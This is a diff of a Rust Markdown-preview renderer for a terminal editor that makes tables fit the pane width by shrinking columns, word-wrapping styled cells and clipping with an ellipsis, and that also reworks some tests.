@@ -14,6 +14,7 @@ use ratatui::layout::Rect;
 use ratatui::style::{Color, Modifier, Style};
 use ratatui::text::{Line, Span};
 use ratatui::widgets::{Paragraph, Widget, Wrap};
+use unicode_segmentation::UnicodeSegmentation;
 
 use crate::highlight::{
     HiSpan, LangKind, LangRegistry, compute_line_starts, highlight_text, lang_for_fence,
@@ -91,6 +92,16 @@ pub struct MarkdownPreview {
     /// the source pane this view was last built from, when it shows another
     /// pane's text rather than its own buffer's. `None` = its own buffer.
     pub follows: Option<(u64, u64)>,
+    /// The preview content width (`text_area.width`) tables in `lines` were
+    /// fitted to (#1056). `None` when built before the pane width was known.
+    pub built_width: Option<u16>,
+    /// Whether `lines` contains any rendered Markdown table, so pane resizes
+    /// only trigger a rebuild when table wrapping can change (#1056).
+    pub has_tables: bool,
+    /// Markdown source retained for resize-refit when the preview does not
+    /// come directly from `Editor::lines` (side previews and docx/media
+    /// cards), stored only when `has_tables` is true (#1056).
+    pub table_source: Option<String>,
 }
 
 impl MarkdownPreview {
@@ -1146,6 +1157,256 @@ fn cells(text: &str) -> usize {
     usize::from(crate::cell_map::CellMap::new(text).width())
 }
 
+/// Minimum cell width a shrunken table column keeps before rows fall back to
+/// clipping with `…` (#1056).
+const MIN_TABLE_COL: usize = 8;
+
+/// One styled run inside a Markdown table cell or rendered table row (#1056).
+#[derive(Clone, Debug)]
+struct TableSpan {
+    text: String,
+    style: Style,
+    link: Option<usize>,
+}
+
+fn push_table_span(out: &mut Vec<TableSpan>, text: &str, style: Style, link: Option<usize>) {
+    if text.is_empty() {
+        return;
+    }
+    if let Some(last) = out.last_mut()
+        && last.style == style
+        && last.link == link
+    {
+        last.text.push_str(text);
+    } else {
+        out.push(TableSpan {
+            text: text.to_string(),
+            style,
+            link,
+        });
+    }
+}
+
+/// Fit column widths to `budget` screen cells, trimming the widest columns
+/// first down to `min(natural, MIN_TABLE_COL)` so short columns keep their
+/// full width while prose columns share the remaining room (#1056).
+fn fit_table_widths(natural: &[usize], budget: Option<usize>) -> Vec<usize> {
+    let cols = natural.len();
+    let mut widths = natural.to_vec();
+    let Some(budget) = budget else {
+        return widths;
+    };
+    if cols == 0 {
+        return widths;
+    }
+    let seps = cols.saturating_sub(1) * 3;
+    let total = widths.iter().sum::<usize>() + seps;
+    if total <= budget {
+        return widths;
+    }
+    let mins: Vec<usize> = natural.iter().map(|&w| w.min(MIN_TABLE_COL)).collect();
+    let avail = budget.saturating_sub(seps);
+    let min_sum: usize = mins.iter().sum();
+    if avail <= min_sum {
+        return mins;
+    }
+    let mut excess = widths.iter().sum::<usize>().saturating_sub(avail);
+    while excess > 0 {
+        let max_w = widths
+            .iter()
+            .zip(&mins)
+            .filter(|&(w, m)| w > m)
+            .map(|(&w, _)| w)
+            .max()
+            .unwrap_or(0);
+        if max_w == 0 {
+            break;
+        }
+        let next_w = widths
+            .iter()
+            .zip(&mins)
+            .filter_map(|(&w, &m)| {
+                if w == max_w && w > m {
+                    Some(m)
+                } else if w < max_w {
+                    Some(w)
+                } else {
+                    None
+                }
+            })
+            .max()
+            .unwrap_or(0);
+        let count = widths
+            .iter()
+            .zip(&mins)
+            .filter(|&(w, m)| *w == max_w && w > m)
+            .count();
+        let step = (max_w - next_w).max(1);
+        let total_drop = step * count;
+        if total_drop <= excess {
+            for (w, &m) in widths.iter_mut().zip(&mins) {
+                if *w == max_w && *w > m {
+                    *w -= step;
+                }
+            }
+            excess -= total_drop;
+        } else {
+            let each = excess / count;
+            let mut rem = excess % count;
+            for (w, &m) in widths.iter_mut().zip(&mins) {
+                if *w == max_w && *w > m {
+                    let d = each + usize::from(rem > 0);
+                    *w -= d;
+                    rem = rem.saturating_sub(1);
+                }
+            }
+            excess = 0;
+        }
+    }
+    widths
+}
+
+/// Word-wrap one table cell's styled spans inside `col_width` screen cells,
+/// returning `(spans, cell_width)` per wrapped sub-line (#1056).
+fn wrap_cell_spans(
+    cell: &[TableSpan],
+    natural_width: usize,
+    col_width: usize,
+) -> Vec<(Vec<TableSpan>, usize)> {
+    if col_width == 0 || cell.is_empty() {
+        return vec![(Vec::new(), 0)];
+    }
+    if natural_width <= col_width {
+        return vec![(cell.to_vec(), natural_width)];
+    }
+
+    struct Unit<'a> {
+        g: &'a str,
+        w: usize,
+        style: Style,
+        link: Option<usize>,
+    }
+    enum Token<'a> {
+        Gap(Unit<'a>),
+        Word(Vec<Unit<'a>>),
+    }
+
+    let mut tokens: Vec<Token<'_>> = Vec::new();
+    for span in cell {
+        for g in span.text.graphemes(true) {
+            if g.chars().all(char::is_whitespace) {
+                if !matches!(tokens.last(), Some(Token::Gap(_))) {
+                    tokens.push(Token::Gap(Unit {
+                        g: " ",
+                        w: 1,
+                        style: span.style,
+                        link: span.link,
+                    }));
+                }
+            } else {
+                let unit = Unit {
+                    g,
+                    w: cells(g),
+                    style: span.style,
+                    link: span.link,
+                };
+                match tokens.last_mut() {
+                    Some(Token::Word(word)) => word.push(unit),
+                    _ => tokens.push(Token::Word(vec![unit])),
+                }
+            }
+        }
+    }
+
+    let mut lines: Vec<(Vec<TableSpan>, usize)> = Vec::new();
+    let mut cur: Vec<TableSpan> = Vec::new();
+    let mut cur_w = 0usize;
+    let mut pending_gap: Option<Unit<'_>> = None;
+
+    for token in tokens {
+        match token {
+            Token::Gap(gap) => {
+                if cur_w > 0 && pending_gap.is_none() {
+                    pending_gap = Some(gap);
+                }
+            }
+            Token::Word(units) => {
+                let word_w: usize = units.iter().map(|u| u.w).sum();
+                let gap_w = pending_gap.as_ref().map_or(0, |u| u.w);
+                if cur_w > 0 && cur_w + gap_w + word_w <= col_width {
+                    if let Some(gap) = pending_gap.take() {
+                        push_table_span(&mut cur, gap.g, gap.style, gap.link);
+                        cur_w += gap.w;
+                    }
+                    for u in units {
+                        push_table_span(&mut cur, u.g, u.style, u.link);
+                    }
+                    cur_w += word_w;
+                } else {
+                    if cur_w > 0 {
+                        lines.push((std::mem::take(&mut cur), cur_w));
+                        cur_w = 0;
+                    }
+                    pending_gap = None;
+                    if word_w <= col_width {
+                        for u in units {
+                            push_table_span(&mut cur, u.g, u.style, u.link);
+                        }
+                        cur_w = word_w;
+                    } else {
+                        for u in units {
+                            if cur_w > 0 && cur_w + u.w > col_width {
+                                lines.push((std::mem::take(&mut cur), cur_w));
+                                cur_w = 0;
+                            }
+                            push_table_span(&mut cur, u.g, u.style, u.link);
+                            cur_w += u.w;
+                        }
+                    }
+                }
+            }
+        }
+    }
+    if !cur.is_empty() || lines.is_empty() {
+        lines.push((cur, cur_w));
+    }
+    lines
+}
+
+/// Clip a rendered table row to `max_width` screen cells with a trailing `…`
+/// when even minimum column widths exceed the pane width (#1056).
+fn clip_table_spans(
+    spans: Vec<TableSpan>,
+    max_width: usize,
+    ellipsis_style: Style,
+) -> Vec<TableSpan> {
+    let total: usize = spans.iter().map(|s| cells(&s.text)).sum();
+    if total <= max_width {
+        return spans;
+    }
+    if max_width == 0 {
+        return Vec::new();
+    }
+    let keep = max_width - 1;
+    let mut out: Vec<TableSpan> = Vec::new();
+    let mut used = 0usize;
+    'outer: for span in spans {
+        for g in span.text.graphemes(true) {
+            let gw = cells(g);
+            if used + gw > keep {
+                break 'outer;
+            }
+            push_table_span(&mut out, g, span.style, span.link);
+            used += gw;
+        }
+    }
+    if used < keep {
+        push_table_span(&mut out, &" ".repeat(keep - used), ellipsis_style, None);
+    }
+    push_table_span(&mut out, "\u{2026}", ellipsis_style, None);
+    out
+}
+
 /// A GitHub alert's icon, title and colour (#1386), as GitHub labels them.
 /// The icons are codicons, one cell wide in a Nerd Font like the Problems
 /// panel's (an emoji is two and would push the title off its bar), and the
@@ -1195,11 +1456,15 @@ struct Renderer<'r> {
     /// Captured runs to show under their fences (#354). Empty for a
     /// document nothing has been run from, which is the common case.
     outputs: BlockOutputs,
-    /// Rows of cell texts while inside a table (row 0 is the header).
-    table: Option<Vec<Vec<String>>>,
+    /// Rows of styled cell spans while inside a table (row 0 is the header).
+    table: Option<Vec<Vec<Vec<TableSpan>>>>,
     /// The open table's per-column alignment from its delimiter row
     /// (`---:`, `:---:`), one entry per column (#861).
     table_aligns: Vec<Alignment>,
+    /// Optional preview content width for fitting tables (#1056).
+    max_width: Option<usize>,
+    /// Set whenever the document contained at least one table (#1056).
+    has_tables: bool,
     /// Directory local image paths resolve against (#176); None keeps
     /// every image a placeholder.
     base_dir: Option<std::path::PathBuf>,
@@ -1406,7 +1671,7 @@ impl Renderer<'_> {
         let status = if out.timed_out {
             Span::styled(
                 " still running".to_string(),
-                Style::default().fg(self.theme.ui(Color::Rgb(0xff, 0xd7, 0x4a))),
+                Style::default().fg(self.theme.ui(Color::Rgb(0xeb, 0xcb, 0x8b))),
             )
         } else {
             match out.exit {
@@ -1447,6 +1712,34 @@ impl Renderer<'_> {
         }
     }
 
+    fn push_table_cell_span(&mut self, text: &str, style: Style) {
+        if let Some(rows) = self.table.as_mut()
+            && let Some(cell) = rows.last_mut().and_then(|row| row.last_mut())
+        {
+            push_table_span(cell, text, style, self.open_link);
+        }
+    }
+
+    fn push_table_line(&mut self, row_spans: Vec<TableSpan>) {
+        let row_spans = match self.max_width {
+            Some(limit) => {
+                clip_table_spans(row_spans, limit, Style::default().fg(self.theme.ui(DIM)))
+            }
+            None => row_spans,
+        };
+        let line_idx = self.out.len();
+        let mut spans = Vec::with_capacity(row_spans.len());
+        for ts in row_spans {
+            if let Some(link_idx) = ts.link
+                && let Some(link) = self.links.links.get_mut(link_idx)
+            {
+                link.spans.push((line_idx, spans.len()));
+            }
+            spans.push(Span::styled(ts.text, ts.style));
+        }
+        self.out.push(Line::from(spans));
+    }
+
     fn end_table(&mut self) {
         let Some(rows) = self.table.take() else {
             return;
@@ -1456,69 +1749,130 @@ impl Renderer<'_> {
             return;
         }
         let cols = rows.iter().map(Vec::len).max().unwrap_or(0);
+        if cols == 0 {
+            return;
+        }
         // Widths in screen cells, not characters (#861): the preview paints
         // `食費` across four cells, and padding it as two pushed that row's
         // `│` two columns right of every other row's. Each cell is measured
-        // once, for both its column's width and its own padding.
+        // once, for both its column's width and its own wrapping/padding.
         let cell_widths: Vec<Vec<usize>> = rows
             .iter()
-            .map(|row| row.iter().map(|cell| cells(cell)).collect())
+            .map(|row| {
+                row.iter()
+                    .map(|cell| {
+                        let plain: String = cell.iter().map(|s| s.text.as_str()).collect();
+                        cells(&plain)
+                    })
+                    .collect()
+            })
             .collect();
-        let mut widths = vec![0usize; cols];
+        let mut natural = vec![0usize; cols];
         for row in &cell_widths {
             for (i, w) in row.iter().enumerate() {
-                widths[i] = widths[i].max(*w);
+                natural[i] = natural[i].max(*w);
             }
         }
         let quote = self.quote_bars();
+        let quote_spans: Vec<TableSpan> = quote
+            .iter()
+            .map(|s| TableSpan {
+                text: s.content.to_string(),
+                style: s.style,
+                link: None,
+            })
+            .collect();
+        let quote_width: usize = quote_spans.iter().map(|s| cells(&s.text)).sum();
+        let table_budget = self.max_width.map(|w| w.saturating_sub(quote_width));
+        let widths = fit_table_widths(&natural, table_budget);
+        let seam_style = Style::default().fg(self.theme.ui(DIM));
         for (r, row) in rows.iter().enumerate() {
-            let mut spans: Vec<Span<'static>> = quote.clone();
-            let style = if r == 0 {
+            let base_style = if r == 0 {
                 Style::default()
                     .fg(self.theme.ui(FG))
                     .add_modifier(Modifier::BOLD)
             } else {
                 Style::default().fg(self.theme.ui(FG))
             };
-            for (i, width) in widths.iter().enumerate() {
-                if i > 0 {
-                    spans.push(Span::styled(
-                        " \u{2502} ",
-                        Style::default().fg(self.theme.ui(DIM)),
-                    ));
+            // Word-wrap each cell inside its fitted column width (#1056).
+            let wrapped_cols: Vec<Vec<(Vec<TableSpan>, usize)>> = (0..cols)
+                .map(|i| {
+                    let cell = row.get(i).map(Vec::as_slice).unwrap_or(&[]);
+                    let nat = cell_widths[r].get(i).copied().unwrap_or(0);
+                    wrap_cell_spans(cell, nat, widths[i])
+                })
+                .collect();
+            let row_lines = wrapped_cols.iter().map(Vec::len).max().unwrap_or(1).max(1);
+            for sub in 0..row_lines {
+                let mut line_spans = quote_spans.clone();
+                for (i, &width) in widths.iter().enumerate() {
+                    if i > 0 {
+                        line_spans.push(TableSpan {
+                            text: String::from(" \u{2502} "),
+                            style: seam_style,
+                            link: None,
+                        });
+                    }
+                    let (sub_spans, used) = wrapped_cols[i]
+                        .get(sub)
+                        .map(|(s, w)| (s.as_slice(), *w))
+                        .unwrap_or((&[], 0));
+                    let pad = width.saturating_sub(used);
+                    // The delimiter row's colons place the text in its column;
+                    // a centred cell's odd cell of slack goes on the right.
+                    let (left, right) = match aligns.get(i) {
+                        Some(Alignment::Right) => (pad, 0),
+                        Some(Alignment::Center) => (pad / 2, pad - pad / 2),
+                        Some(Alignment::Left | Alignment::None) | None => (0, pad),
+                    };
+                    if left > 0 {
+                        line_spans.push(TableSpan {
+                            text: " ".repeat(left),
+                            style: base_style,
+                            link: None,
+                        });
+                    }
+                    for sp in sub_spans {
+                        let style = if r == 0 {
+                            sp.style.add_modifier(Modifier::BOLD)
+                        } else {
+                            sp.style
+                        };
+                        line_spans.push(TableSpan {
+                            text: sp.text.clone(),
+                            style,
+                            link: sp.link,
+                        });
+                    }
+                    if right > 0 {
+                        line_spans.push(TableSpan {
+                            text: " ".repeat(right),
+                            style: base_style,
+                            link: None,
+                        });
+                    }
                 }
-                let cell = row.get(i).map(String::as_str).unwrap_or("");
-                let used = cell_widths[r].get(i).copied().unwrap_or(0);
-                let pad = width.saturating_sub(used);
-                // The delimiter row's colons place the text in its column;
-                // a centred cell's odd cell of slack goes on the right.
-                let (left, right) = match aligns.get(i) {
-                    Some(Alignment::Right) => (pad, 0),
-                    Some(Alignment::Center) => (pad / 2, pad - pad / 2),
-                    Some(Alignment::Left | Alignment::None) | None => (0, pad),
-                };
-                spans.push(Span::styled(
-                    format!("{}{cell}{}", " ".repeat(left), " ".repeat(right)),
-                    style,
-                ));
+                self.push_table_line(line_spans);
             }
-            self.out.push(Line::from(spans));
             if r == 0 {
-                // Header separator: ─ runs joined by ┼ at each column seam.
-                let mut sep: Vec<Span<'static>> = quote.clone();
+                // Header separator: ─ runs joined by ┼ at each column seam,
+                // sized to the fitted column widths (#1056).
+                let mut sep = quote_spans.clone();
                 for (i, width) in widths.iter().enumerate() {
                     if i > 0 {
-                        sep.push(Span::styled(
-                            "\u{2500}\u{253c}\u{2500}",
-                            Style::default().fg(self.theme.ui(DIM)),
-                        ));
+                        sep.push(TableSpan {
+                            text: String::from("\u{2500}\u{253c}\u{2500}"),
+                            style: seam_style,
+                            link: None,
+                        });
                     }
-                    sep.push(Span::styled(
-                        "\u{2500}".repeat(*width),
-                        Style::default().fg(self.theme.ui(DIM)),
-                    ));
+                    sep.push(TableSpan {
+                        text: "\u{2500}".repeat(*width),
+                        style: seam_style,
+                        link: None,
+                    });
                 }
-                self.out.push(Line::from(sep));
+                self.push_table_line(sep);
             }
         }
         self.out.push(Line::default());
@@ -1537,6 +1891,26 @@ pub fn render_markdown(
     render_markdown_with_images(text, theme, registry, None).0
 }
 
+/// Like [`render_markdown`], fitting tables to `max_width` screen cells
+/// (#1056).
+#[cfg_attr(not(test), allow(dead_code))]
+pub fn render_markdown_to_width(
+    text: &str,
+    theme: Theme,
+    registry: &mut LangRegistry,
+    max_width: usize,
+) -> Vec<Line<'static>> {
+    render_markdown_mapped_at_width(
+        text,
+        theme,
+        registry,
+        None,
+        BlockOutputs::new(),
+        Some(max_width),
+    )
+    .0
+}
+
 /// Like [`render_markdown`], resolving local images against `base_dir`
 /// into reserved blocks (#176).
 pub fn render_markdown_with_images(
@@ -1548,6 +1922,26 @@ pub fn render_markdown_with_images(
     let (lines, images, _) =
         render_markdown_full(text, theme, registry, base_dir, BlockOutputs::new());
     (lines, images)
+}
+
+/// Like [`render_markdown_with_images`], fitting tables to `max_width` screen
+/// cells when `Some` (#1056) and reporting whether any table was rendered.
+pub fn render_markdown_with_images_at_width(
+    text: &str,
+    theme: Theme,
+    registry: &mut LangRegistry,
+    base_dir: Option<&std::path::Path>,
+    max_width: Option<usize>,
+) -> (Vec<Line<'static>>, Vec<MdImage>, bool) {
+    let (lines, images, _, _, _, has_tables) = render_markdown_mapped_at_width(
+        text,
+        theme,
+        registry,
+        base_dir,
+        BlockOutputs::new(),
+        max_width,
+    );
+    (lines, images, has_tables)
 }
 
 /// [`render_markdown_with_images`] plus the runnable fences (#353).
@@ -1577,6 +1971,28 @@ pub fn render_markdown_mapped(
     Vec<MdRunnable>,
     SourceMap,
     MdLinks,
+) {
+    let (lines, images, runnables, source_map, links, _) =
+        render_markdown_mapped_at_width(text, theme, registry, base_dir, outputs, None);
+    (lines, images, runnables, source_map, links)
+}
+
+/// [`render_markdown_mapped`] with an optional preview content width for
+/// table fitting (#1056), also reporting whether any table was rendered.
+pub fn render_markdown_mapped_at_width(
+    text: &str,
+    theme: Theme,
+    registry: &mut LangRegistry,
+    base_dir: Option<&std::path::Path>,
+    outputs: BlockOutputs,
+    max_width: Option<usize>,
+) -> (
+    Vec<Line<'static>>,
+    Vec<MdImage>,
+    Vec<MdRunnable>,
+    SourceMap,
+    MdLinks,
+    bool,
 ) {
     let mut source_map: Vec<(usize, usize)> = Vec::new();
     // `$…$` and `$$…$$` math (#1564), as VS Code's preview and GitHub read
@@ -1615,6 +2031,8 @@ pub fn render_markdown_mapped(
         outputs,
         table: None,
         table_aligns: Vec::new(),
+        max_width,
+        has_tables: false,
         base_dir: base_dir.map(|p| p.to_path_buf()),
         images: Vec::new(),
         suppress_inline: false,
@@ -1733,59 +2151,70 @@ pub fn render_markdown_mapped(
                     });
                 }
                 Tag::Image { dest_url, .. } => {
-                    // Local, existing, decodable images reserve blank
-                    // lines the app's inline-image overlay paints into
-                    // (#176). Remote URLs and misses keep the labelled
-                    // placeholder - the preview never fetches.
-                    let local = (!dest_url.contains("://"))
-                        .then(|| {
-                            r.base_dir
-                                .as_ref()
-                                .map(|d| local_image_path(d, dest_url.as_ref()))
-                        })
-                        .flatten()
-                        .flatten();
-                    // Capped like the editor's image tab and the notebook
-                    // viewer: the preview reads and decodes the whole file
-                    // on the render thread, and any README could name a
-                    // huge one.
-                    let dims = local
-                        .as_ref()
-                        .filter(|p| std::fs::metadata(p).is_ok_and(|m| m.len() <= 25 * 1024 * 1024))
-                        .and_then(|p| image::image_dimensions(p).ok())
-                        .filter(|&(w, h)| u64::from(w) * u64::from(h) <= 64_000_000);
-                    if let (Some(path), Some((px_w, px_h))) = (local, dims) {
-                        r.ensure_blank();
-                        // Cells are roughly twice as tall as wide; the
-                        // preview column is ~72 cells. Clamped so a tall
-                        // banner cannot swallow the viewport.
-                        let rows = ((px_h as f32 / px_w.max(1) as f32) * 72.0 / 2.0)
-                            .round()
-                            .clamp(3.0, 18.0) as u16;
-                        let first_line = r.out.len();
-                        for _ in 0..rows {
-                            r.out.push(Line::default());
-                        }
-                        r.images.push(MdImage {
-                            first_line,
-                            rows,
-                            path,
-                        });
-                        r.suppress_inline = true;
-                    } else {
-                        // Through `push_span`, so a badge inside a link
-                        // follows it.
+                    if r.table.is_some() {
                         let style = Style::default()
                             .fg(theme.ui(DIM))
                             .add_modifier(Modifier::ITALIC);
-                        r.push_span(Span::styled("\u{f03e} ", style));
-                        r.push_span(Span::styled(format!("({dest_url}) "), style));
+                        r.push_table_cell_span("\u{f03e} ", style);
+                        r.push_table_cell_span(&format!("({dest_url}) "), style);
+                    } else {
+                        // Local, existing, decodable images reserve blank
+                        // lines the app's inline-image overlay paints into
+                        // (#176). Remote URLs and misses keep the labelled
+                        // placeholder - the preview never fetches.
+                        let local = (!dest_url.contains("://"))
+                            .then(|| {
+                                r.base_dir
+                                    .as_ref()
+                                    .map(|d| local_image_path(d, dest_url.as_ref()))
+                            })
+                            .flatten()
+                            .flatten();
+                        // Capped like the editor's image tab and the notebook
+                        // viewer: the preview reads and decodes the whole file
+                        // on the render thread, and any README could name a
+                        // huge one.
+                        let dims = local
+                            .as_ref()
+                            .filter(|p| {
+                                std::fs::metadata(p).is_ok_and(|m| m.len() <= 25 * 1024 * 1024)
+                            })
+                            .and_then(|p| image::image_dimensions(p).ok())
+                            .filter(|&(w, h)| u64::from(w) * u64::from(h) <= 64_000_000);
+                        if let (Some(path), Some((px_w, px_h))) = (local, dims) {
+                            r.ensure_blank();
+                            // Cells are roughly twice as tall as wide; the
+                            // preview column is ~72 cells. Clamped so a tall
+                            // banner cannot swallow the viewport.
+                            let rows = ((px_h as f32 / px_w.max(1) as f32) * 72.0 / 2.0)
+                                .round()
+                                .clamp(3.0, 18.0) as u16;
+                            let first_line = r.out.len();
+                            for _ in 0..rows {
+                                r.out.push(Line::default());
+                            }
+                            r.images.push(MdImage {
+                                first_line,
+                                rows,
+                                path,
+                            });
+                            r.suppress_inline = true;
+                        } else {
+                            // Through `push_span`, so a badge inside a link
+                            // follows it.
+                            let style = Style::default()
+                                .fg(theme.ui(DIM))
+                                .add_modifier(Modifier::ITALIC);
+                            r.push_span(Span::styled("\u{f03e} ", style));
+                            r.push_span(Span::styled(format!("({dest_url}) "), style));
+                        }
                     }
                 }
                 Tag::Table(aligns) => {
                     r.ensure_blank();
                     r.table = Some(Vec::new());
                     r.table_aligns = aligns;
+                    r.has_tables = true;
                 }
                 // Metadata for the site generator, not the page: hidden, as
                 // VS Code's preview hides it.
@@ -1804,7 +2233,7 @@ pub fn render_markdown_mapped(
                     if let Some(rows) = r.table.as_mut()
                         && let Some(row) = rows.last_mut()
                     {
-                        row.push(String::new());
+                        row.push(Vec::new());
                     }
                 }
                 _ => {}
@@ -1852,9 +2281,10 @@ pub fn render_markdown_mapped(
                 TagEnd::Link => {
                     r.link = r.link.saturating_sub(1);
                     r.open_link = None;
-                    // A link that drew nothing (empty text, a table cell)
-                    // has nothing to click.
-                    if r.links.links.last().is_some_and(|l| l.spans.is_empty()) {
+                    // Links inside tables record their spans at `end_table`;
+                    // empty links anywhere are pruned after the loop.
+                    if r.table.is_none() && r.links.links.last().is_some_and(|l| l.spans.is_empty())
+                    {
                         r.links.links.pop();
                     }
                 }
@@ -1866,10 +2296,9 @@ pub fn render_markdown_mapped(
                 if r.suppress_inline {
                 } else if let Some((_, buf)) = r.code_block.as_mut() {
                     buf.push_str(&text);
-                } else if let Some(rows) = r.table.as_mut() {
-                    if let Some(cell) = rows.last_mut().and_then(|row| row.last_mut()) {
-                        cell.push_str(&text);
-                    }
+                } else if r.table.is_some() {
+                    let style = r.inline_style();
+                    r.push_table_cell_span(&text, style);
                 } else {
                     if r.heading.is_some() {
                         r.heading_text.push_str(&text);
@@ -1880,10 +2309,8 @@ pub fn render_markdown_mapped(
             }
             Event::Code(code) => {
                 if r.suppress_inline {
-                } else if let Some(rows) = r.table.as_mut() {
-                    if let Some(cell) = rows.last_mut().and_then(|row| row.last_mut()) {
-                        cell.push_str(&code);
-                    }
+                } else if r.table.is_some() {
+                    r.push_table_cell_span(&code, Style::default().fg(theme.ui(CODE)));
                 } else {
                     if r.heading.is_some() {
                         r.heading_text.push_str(&code);
@@ -1897,10 +2324,9 @@ pub fn render_markdown_mapped(
             Event::InlineMath(tex) => {
                 let text = crate::tex_text::to_unicode(&tex).replace('\n', " ");
                 if r.suppress_inline {
-                } else if let Some(rows) = r.table.as_mut() {
-                    if let Some(cell) = rows.last_mut().and_then(|row| row.last_mut()) {
-                        cell.push_str(&text);
-                    }
+                } else if r.table.is_some() {
+                    let style = r.inline_style().add_modifier(Modifier::ITALIC);
+                    r.push_table_cell_span(&text, style);
                 } else {
                     let style = r.inline_style().add_modifier(Modifier::ITALIC);
                     r.push_text(&text, style);
@@ -1911,10 +2337,9 @@ pub fn render_markdown_mapped(
             Event::DisplayMath(tex) => {
                 let text = crate::tex_text::to_unicode(&tex);
                 if r.suppress_inline {
-                } else if let Some(rows) = r.table.as_mut() {
-                    if let Some(cell) = rows.last_mut().and_then(|row| row.last_mut()) {
-                        cell.push_str(&text.replace('\n', " "));
-                    }
+                } else if r.table.is_some() {
+                    let style = r.inline_style().add_modifier(Modifier::ITALIC);
+                    r.push_table_cell_span(&text.replace('\n', " "), style);
                 } else {
                     r.flush_line();
                     let style = Style::default()
@@ -1931,12 +2356,21 @@ pub fn render_markdown_mapped(
             Event::SoftBreak => {
                 if !r.suppress_inline {
                     let style = r.inline_style();
-                    r.push_text(" ", style);
+                    if r.table.is_some() {
+                        r.push_table_cell_span(" ", style);
+                    } else {
+                        r.push_text(" ", style);
+                    }
                 }
             }
             Event::HardBreak => {
                 if !r.suppress_inline {
-                    r.flush_line();
+                    if r.table.is_some() {
+                        let style = r.inline_style();
+                        r.push_table_cell_span(" ", style);
+                    } else {
+                        r.flush_line();
+                    }
                 }
             }
             Event::Rule => {
@@ -1999,6 +2433,7 @@ pub fn render_markdown_mapped(
     for run in &mut r.runnables {
         run.first_line -= removed_front;
     }
+    r.links.links.retain(|l| !l.spans.is_empty());
     for link in &mut r.links.links {
         for span in &mut link.spans {
             span.0 -= removed_front;
@@ -2013,7 +2448,14 @@ pub fn render_markdown_mapped(
     // block that starts on its parent's line would repeat it, so keep the
     // first of any run that does not advance.
     source_map.dedup_by(|b, a| b.0 <= a.0 || b.1 < a.1);
-    (r.out, r.images, r.runnables, source_map, r.links)
+    (
+        r.out,
+        r.images,
+        r.runnables,
+        source_map,
+        r.links,
+        r.has_tables,
+    )
 }
 
 impl MarkdownPreview {
@@ -2110,6 +2552,25 @@ fn local_image_path(base: &std::path::Path, dest: &str) -> Option<std::path::Pat
 mod tests {
     use super::*;
 
+    fn text_of(line: &Line) -> String {
+        line.spans.iter().map(|s| s.content.as_ref()).collect()
+    }
+
+    fn all_text(lines: &[Line]) -> String {
+        lines.iter().map(text_of).collect::<Vec<_>>().join("\n")
+    }
+
+    fn render(text: &str) -> Vec<Line<'static>> {
+        render_markdown(text, Theme::default(), &mut LangRegistry::new())
+    }
+
+    fn preview_rows(md: &str) -> Vec<String> {
+        let mut reg = LangRegistry::new();
+        let (lines, ..) =
+            render_markdown_mapped(md, Theme::default(), &mut reg, None, BlockOutputs::new());
+        lines.iter().map(text_of).collect()
+    }
+
     /// #2809 review: a fence check that said no is made again later, so a
     /// node found after the first look gives the fence its ▷; a yes is kept.
     #[test]
@@ -2123,13 +2584,16 @@ mod tests {
         assert!(check.known(|| panic!("a yes is kept")));
     }
 
+    /// Local image resolution URL-decodes destinations without query/fragment,
+    /// reserves blank anchored rows, suppresses reserved alt text while keeping
+    /// placeholder alt text, and survives leading/trailing blank trims (#196).
     #[test]
-    fn image_destinations_are_url_decoded_without_query_or_fragment() {
-        let dir = tempfile::tempdir().unwrap();
-        std::fs::write(dir.path().join("Screen Shot.png"), b"x").unwrap();
-        std::fs::write(dir.path().join("100%.png"), b"x").unwrap();
+    fn local_images_decode_urls_reserve_rows_and_survive_trim() {
+        let tmp = tempfile::tempdir().unwrap();
+        std::fs::write(tmp.path().join("Screen Shot.png"), b"x").unwrap();
+        std::fs::write(tmp.path().join("100%.png"), b"x").unwrap();
         let hit =
-            |d: &str| local_image_path(dir.path(), d).map(|p| p.file_name().unwrap().to_owned());
+            |d: &str| local_image_path(tmp.path(), d).map(|p| p.file_name().unwrap().to_owned());
         assert_eq!(hit("Screen%20Shot.png").unwrap(), "Screen Shot.png");
         assert_eq!(
             hit("Screen%20Shot.png?raw=true").unwrap(),
@@ -2138,203 +2602,23 @@ mod tests {
         assert_eq!(hit("Screen%20Shot.png#top").unwrap(), "Screen Shot.png");
         assert_eq!(hit("100%.png").unwrap(), "100%.png");
         assert!(hit("missing.png").is_none());
-    }
 
-    #[test]
-    fn scroll_sync_interpolates_rows_through_a_wrapped_paragraph() {
-        let rows = [0, 40, 41];
-        let mid = row_for_source(&[(0, 0), (11, 2)], &rows, 6).unwrap();
-        assert!(mid < 40, "inside the paragraph, got {mid}");
-        assert_eq!(
-            row_for_source(&[(0, 0), (2, 2)], &rows, 7),
-            Some(41),
-            "past the end clamps"
-        );
-    }
-
-    fn line_text(l: &Line) -> String {
-        l.spans.iter().map(|s| s.content.as_ref()).collect()
-    }
-
-    fn preview_rows(md: &str) -> Vec<String> {
-        let mut reg = LangRegistry::new();
-        let (lines, ..) =
-            render_markdown_mapped(md, Theme::default(), &mut reg, None, BlockOutputs::new());
-        lines.iter().map(line_text).collect()
-    }
-
-    /// The issue's file (#1564): inline math reads as symbols, and the
-    /// `$$` block keeps its own line without the markers.
-    #[test]
-    fn math_renders_as_symbols_and_display_math_keeps_its_line() {
-        let rows = preview_rows(
-            "# Math\n\nEuler: $e^{i\\pi} + 1 = 0$ inline.\n\n$$\n\\sum_{k=1}^{n} k = \\frac{n(n+1)}{2}\n$$\n\nDone.\n",
-        );
-        assert!(
-            rows.iter().any(|r| r == "Euler: e^(iπ) + 1 = 0 inline."),
-            "{rows:#?}"
-        );
-        let display = rows
-            .iter()
-            .find(|r| r.contains('∑'))
-            .expect("the display block is rendered");
-        assert_eq!(display, "    ∑ₖ₌₁ⁿ k = n(n+1)/2");
-        assert!(rows.iter().all(|r| !r.contains("$$") && !r.contains('\\')));
-        assert!(rows.iter().any(|r| r == "Done."));
-    }
-
-    #[test]
-    fn display_math_rows_stay_on_their_own_lines() {
-        let rows = preview_rows("$$\n\\begin{aligned}\na &= b \\\\\n  &= c\n\\end{aligned}\n$$\n");
-        let math: Vec<&str> = rows
-            .iter()
-            .map(String::as_str)
-            .filter(|r| !r.is_empty())
-            .collect();
-        assert_eq!(math, ["    a = b", "    = c"]);
-    }
-
-    #[test]
-    fn inline_math_is_italic_and_in_tables() {
-        let mut reg = LangRegistry::new();
-        let (lines, ..) = render_markdown_mapped(
-            "Area $\\pi r^2$.\n",
-            Theme::default(),
-            &mut reg,
-            None,
